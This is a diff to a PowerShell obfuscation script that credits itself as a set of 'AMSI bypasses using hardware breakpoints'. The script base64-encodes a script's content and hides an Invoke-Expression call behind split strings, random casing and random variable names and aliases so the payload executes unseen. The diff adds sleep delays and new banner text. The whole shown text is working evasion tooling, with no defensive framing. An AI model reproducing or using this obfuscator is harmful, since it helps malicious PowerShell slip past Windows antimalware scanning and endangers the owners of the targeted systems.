@@ -20,10 +20,15 @@ Function Get-Randomtext
 
 
 $obfuscatedName0 = Get-Randomtext;
+sleep 0.5
 $obfuscatedName1 = Get-Randomtext;
+sleep 0.5
 $obfuscatedName2 = Get-Randomtext;
+sleep 0.5
 $obfuscatedName3 = Get-Randomtext;
+sleep 0.5
 $obfuscatedName4 = Get-Randomtext;
+sleep 0.5
 
 $enc = [system.Text.Encoding]::ASCII
 $base64 = [Convert]::ToBase64String($enc.GetBytes($content) )
@@ -37,6 +42,9 @@ $RandomIEX = (("iN"+"voK"+"e"+"-"+"eXP"+"re"+"sSi"+"oN" -split "(.{$(Get-Random(
 $RandomCode = '$'+$obfuscatedName3+' = ' + $RandomIEX + ' ; New-Alias -name '+$obfuscatedName4+' -Value $'+$obfuscatedName3+' -Force ;'  + $RandomCode +' '+$obfuscatedName4+' $'+$obfuscatedName2+' ;'
 $RandomCode = ($RandomCode -split "" | %{if(@(0..1) | Get-Random){$_.toUpper()}else{$_.toLower()}}) -join "" ; 
 $content = $content + $RandomCode
-Write-Host "[OK]" -ForegroundColor Green ;
+
+Write-Host "Obfuscated Fire and Forget Amsi bypasses using" -ForegroundColor Red ;
+Write-Host "HardWare Breakpoints by Maximilian Barz (S.1.l.k.y)" -ForegroundColor Red ;
+Write-Host "[Obfuscation completed]" -ForegroundColor Green ;
 
 $content | out-file $filename
